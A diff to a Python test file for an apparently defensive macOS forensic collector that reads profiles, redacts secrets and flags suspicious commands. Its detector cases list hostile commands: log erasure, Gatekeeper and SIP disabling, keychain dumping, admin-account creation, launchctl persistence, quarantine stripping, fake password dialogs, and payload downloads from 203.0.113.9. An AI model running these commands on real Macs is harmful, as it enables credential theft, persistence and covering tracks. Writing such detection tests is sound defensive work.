@@ -27,10 +27,13 @@ ZONE = ("file:/etc/timezone", "read", "from the link /etc/localtime", "Europe/Be
 ORDINARY = [(1, 0, 0, "/sbin/launchd", "/sbin/launchd"), (300, 1, 501, "/Applications/Notes Plus.app/Contents/MacOS/Notes Plus", "/Applications/Notes Plus.app/Contents/MacOS/Notes Plus"), (900, 1, 0, "/bin/sh", "sh afa-collect-macos.sh")]
 
 
+NO_PROFILES = ("live:profiles", "read", "", "said There are no configuration profiles installed ")
+
+
 def mac(tmp_path, *sections, about=HOST, zone=ZONE, whole=True, name="mac-9.afa"):
     """A Mac out of these sections, with an empty answer of every other source."""
     have = {s[0] for s in sections}
-    rest = [(f"live:{k}", "read", "", "") for k in ("programs", "files", "sockets", "kexts", "sysext", "who", "signatures", "accounts", "last", "background", "unified", "kept", "hooks", "suid") if f"live:{k}" not in have] if whole else []
+    rest = [(f"live:{k}", "read", "", "") for k in ("programs", "files", "sockets", "kexts", "sysext", "who", "signatures", "accounts", "last", "background", "unified", "kept", "hooks", "suid", "also") if f"live:{k}" not in have] + [NO_PROFILES] * ("live:profiles" not in have) if whole else []
     p = stream(tmp_path, about, NAME, zone, *sections, *rest, ("live:end", "read", "", "older_logs 0"), name=name)
     p.write_text(p.read_text(encoding="utf-8").replace("AFA-LINUX 1 ", "AFA-MACOS 1 ", 1), encoding="utf-8")
     h, = linux.load(p)
@@ -70,7 +73,7 @@ class TestTheScript:
         ours = set(re.findall(r"^\s*([a-z_]+)\(\) [{(]", CODE, re.M)) | {"waits"}
         words = {"if", "then", "else", "elif", "fi", "for", "do", "done", "while", "case", "esac", "in", "unset", "export", "exec", "exit", "echo", "printf", "read", "command", "return", "continue", "shift", "refused"}
         assert ran - ours - words <= {"awk", "base64", "cat", "codesign", "csrutil", "cut", "date", "dscl", "find", "fold", "grep", "head", "hostname", "id", "kmutil", "last", "log", "ls", "lsof", "perl", "plutil", "ps", "readlink", "scutil", "sed", "sfltool",
-                                      "sort", "spctl", "stat", "sw_vers", "sysctl", "systemextensionsctl", "tail", "tr", "uname", "who"}, ran - ours - words
+                                      "sort", "spctl", "stat", "profiles", "xattr", "sw_vers", "sysctl", "systemextensionsctl", "tail", "tr", "uname", "who"}, ran - ours - words
 
     def test_the_questions_only_ask(self):
         """Many of Apple's programs show and change. Each form that is used is on this list."""
@@ -78,6 +81,7 @@ class TestTheScript:
         assert set(re.findall(r"\bcsrutil (\w+)", BODY)) == {"status"} and set(re.findall(r"\bspctl (\S+)", BODY)) == {"--status"} and set(re.findall(r"\bkmutil (\w+)", BODY)) == {"showloaded"}
         assert set(re.findall(r"\bsfltool (\w+)", BODY)) == {"dumpbtm"} and set(re.findall(r"\bsystemextensionsctl (\w+)", BODY)) == {"list"} and set(re.findall(r"\bplutil (-\w+)", BODY)) == {"-extract"} and BODY.count("xml1 -o - -") == BODY.count("plutil -extract") == 1
         assert set(re.findall(r"\bsysctl (-\w+ \S+)", BODY)) == {"-n kern.boottime"} and set(re.findall(r"\bscutil (--\w+)", BODY)) == {"--get"}
+        assert set(re.findall(r"\bprofiles (?!permissions\b)(\w+ .*?) \|", BODY)) == {"show -type configuration -all -output stdout-xml"} and set(re.findall(r"\bxattr (-\w+ \S+)", BODY)) == {"-p com.apple.quarantine", "-px com.apple.metadata:kMDItemWhereFroms"}
         for word in ("launchctl", "defaults", "ShadowHash", "authentication_authority", "kill", "rm", "curl", "vmmap", "tccutil", "systemsetup"):
             assert not re.search(rf"(?<![\w/\"]){word}", BODY), word
 
@@ -100,6 +104,19 @@ class TestTheScript:
         assert h["system"] == "macOS" and "cut off" not in said and "The unified log was not read to its end" in said and "The accounts: the program that was asked said nothing" in said, said
 
     @pytest.mark.skipif(sys.platform == "win32" or not shutil.which("sh"), reason="needs a shell")
+    @pytest.mark.skipif(not shutil.which("perl"), reason="needs perl")
+    def test_no_setting_of_a_profile_leaves_the_mac(self):
+        one = {"ProfileDisplayName": "Wi-Fi <&>\nlevel fake", "ProfileIdentifier": "com.x.wifi", "ProfileInstallDate": "2026-04-01 10:00:00 +0000", "ProfileOrganization": "Example Corp", "ProfileVerificationState": "verified", "ConsentText": {"default": "x"},
+               "ProfileItems": [{"PayloadType": "com.apple.wifi.managed", "PayloadDisplayName": "W", "PayloadContent": {"Password": "hunter2", "PayloadType": "deep", "Inner": [{"PayloadType": "deeper"}]}, "PayloadIdentifier": "i", "Password": "hunter2"},
+                                {"PayloadType": "com.apple.security.root", "PayloadContent": b"abc"}], "ProfileRemovalDisallowed": "true"}
+        pick = re.search(r"^PICK='(.*?)'$", CODE, re.S | re.M)[1]
+        run = lambda data: subprocess.run(["perl", "-e", pick], input=data, capture_output=True, timeout=60).stdout.decode()          # noqa: E731
+        out = run(plistlib.dumps({"_computerlevel": [one, one], "ann": [{**one, "ProfileDisplayName": "Mine"}]}))
+        assert "hunter2" not in out and "deep" not in out and "\nlevel fake" not in out
+        rows, whole = macos.macdata.profiles(out)
+        assert whole and [(p["level"], p["name"], p["fixed"], p["kinds"]) for p in rows] == [("_computerlevel", "Wi-Fi <&> level fake", True, ["com.apple.wifi.managed", "com.apple.security.root"])] * 2 + [("ann", "Mine", True, ["com.apple.wifi.managed", "com.apple.security.root"])]
+        assert macos.macdata.profiles(run(b"There are no configuration profiles installed\n")) == ([], True) and macos.macdata.profiles(run(b"")) == ([], False) and not macos.macdata.profiles(run(plistlib.dumps({"_computerlevel": [one, one]})[:-60]))[1] and not macos.macdata.profiles(run(b"profiles: error"))[1]
+
     def test_wrong_words(self):
         assert subprocess.run(["sh", str(SCRIPT), "30; id"], capture_output=True).returncode == 2
 
@@ -362,11 +379,18 @@ class TestWhatStartsByItself:
 
 class TestCommands:
     @pytest.mark.parametrize("command,sign", [("sudo log erase --all", "tracks"), ("sudo spctl --master-disable", "watchers off"), ("csrutil disable", "watchers off"), ("security dump-keychain -d login.keychain", "credentials"), ("security find-generic-password -wa Chrome", "credentials"),
-                                              ("cp a.plist ~/Library/LaunchAgents/", "keeps access"), ("sudo dscl . -append /Groups/admin GroupMembership bo", "keeps access"), ("sysadminctl -addUser bo -admin", "keeps access"), ("dseditgroup -o edit -a bo -t user admin", "keeps access"), ("/Users/Shared/upd", "odd place"), ("/private/tmp/x", "odd place")])
+                                              ("cp a.plist ~/Library/LaunchAgents/", "keeps access"), ("sudo dscl . -append /Groups/admin GroupMembership bo", "keeps access"), ("sysadminctl -addUser bo -admin", "keeps access"), ("dseditgroup -o edit -a bo -t user admin", "keeps access"), ("/Users/Shared/upd", "odd place"), ("/private/tmp/x", "odd place"),
+                                              ("launchctl load -w ~/Library/LaunchAgents/com.apple.updates.plist", "start entry"), ("sudo launchctl bootstrap system /Library/LaunchDaemons/com.apple.upd.plist", "start entry"), ("launchctl load /Users/Shared/x.plist", "start entry"),
+                                              ("xattr -c /tmp/update", "check avoided"), ("sudo xattr -r -d com.apple.quarantine /Users/Shared/upd", "check avoided"), ("xattr -cr '/private/tmp/App.app'", "check avoided"), ("spctl --add /tmp/x", "check avoided"), ("sudo spctl --global-disable", "watchers off"),
+                                              ("osascript -e 'display dialog \"macOS wants to make changes\" default answer \"\" with hidden answer'", "asks for a password"), ("osascript -e 'display dialog \"Your password:\" default answer \"\"'", "asks for a password"), ("dscl . -authonly ann hunter2", "asks for a password"),
+                                              ("chmod +x /Users/Shared/upd", "prepares a program"), ("chmod u+x \"/Users/Shared/upd\"", "prepares a program"), ("wget -P /tmp http://203.0.113.9/upd", "prepares a program"), ("cd ~/Library/LaunchAgents && launchctl load com.apple.updates.plist", "start entry"), ("osascript -e 'display dialog \"PASSWORD:\" default answer \"\"'", "asks for a password"), ("dscl . -authonly", "asks for a password"), ("curl -so /Users/Shared/upd http://203.0.113.9/upd", "prepares a program"), ("curl http://203.0.113.9:8080/a > /tmp/a", "prepares a program"), ("wget -O /tmp/a 203.0.113.9/a", "prepares a program")])
     def test_what_stands_out_on_a_mac(self, command, sign):
         assert sign in dict(linux.signs(command))
 
-    @pytest.mark.parametrize("command", ["git log erase", "log show --last 1h", "spctl --status", "csrutil status", "security find-identity -v -p codesigning", "security find-generic-password -a x", "dscl . -read /Groups/admin", "ls ~/Library/LaunchAgents/", "brew install jq", "open /Users/Shared", "sudo systemsetup -getremotelogin", "launchctl list"])
+    @pytest.mark.parametrize("command", ["git log erase", "log show --last 1h", "spctl --status", "csrutil status", "security find-identity -v -p codesigning", "security find-generic-password -a x", "dscl . -read /Groups/admin", "ls ~/Library/LaunchAgents/", "brew install jq", "open /Users/Shared", "sudo systemsetup -getremotelogin", "launchctl list",
+                                         "launchctl load -w ~/Library/LaunchAgents/homebrew.mxcl.postgresql@16.plist", "launchctl bootstrap gui/501 /Users/ann/Library/LaunchAgents/homebrew.mxcl.redis.plist", "sudo launchctl load -w /System/Library/LaunchDaemons/com.apple.locate.plist", "launchctl kickstart -k gui/501/homebrew.mxcl.redis", "sudo launchctl load /Library/LaunchDaemons/com.example.app.plist",
+                                         "xattr -cr /Applications/MarkText.app", "xattr -d com.apple.quarantine ~/Downloads/tool", "xattr -l /tmp/x", "xattr -p com.apple.quarantine /tmp/x", "spctl --assess -v /Applications/X.app", "osascript -e 'display dialog \"The build is done\"'", "osascript -e 'display notification \"ok\"'",
+                                         "osascript -e 'display dialog \"Name of the branch:\" default answer \"main\"'", "chmod +x build.sh", "chmod +x /tmp/install.sh", "chmod 644 /Users/Shared/a.txt", "chmod 755 /Users/Shared/company", "chmod a+rwx /Users/Shared/photos", "curl -o /tmp/ip http://100.64.0.3/x", "curl -sS https://x.example.com/ --dns-servers 8.8.8.8 -o /tmp/x", "launchctl unload com.example.plist", "chmod 755 build.sh && ls /Users/Shared/", "curl -so /tmp/a.tgz https://example.org/a.tgz", "curl -o /tmp/a http://10.0.4.9/a", "curl -s 203.0.113.9", "curl -o a.tgz http://203.0.113.9/a.tgz", "dscl . -read /Users/ann"])
     def test_everyday_commands_are_quiet(self, command):
         assert linux.signs(command) == ()
 
@@ -394,6 +418,15 @@ class TestOverSsh:
             return {"file": str(out), "sha256": "A", "trouble": []}
         run({**got, "memory": "code", "exclude": ["mac-02"]}, tmp_path / "s", collect=collect, fence=Fence(["mac-02"], addresses=lambda n: ["10.0.0.7"] if n == "mac-01" else ["10.0.0.8"], names=lambda a: []), real=lambda t, p: "")
         assert seen == [("ann@mac-01", "macos", True, {})] and (tmp_path / "s" / "linux" / "mac-01.afa").exists()
+
+
+def test_the_trail_from_a_mac(tmp_path):
+    """An account whose program runs from an odd folder leads on, without a telling command. The same account with an ordinary program leads nowhere."""
+    people = ("live:accounts", "read", "", "account ann\nuid 501\nhome /Users/ann\nshell /bin/zsh\nadmins root ann")
+    typed = ("file:/Users/ann/.zsh_history", "read", "", b"ls\nssh build@db-7\n")
+    h = mac(tmp_path, *running(*ORDINARY, (400, 1, 501, "/Users/Shared/.x/upd", "/Users/Shared/.x/upd")), people, typed)
+    assert [(x["host"], x["user"]) for x in h["onward"]] == [("db-7", "ann")]
+    assert not mac(tmp_path, *running(*ORDINARY), people, typed)["onward"] and "stood_out" not in h["live"] and "uids" not in h
 
 
 def test_a_mac_in_a_case(tmp_path):
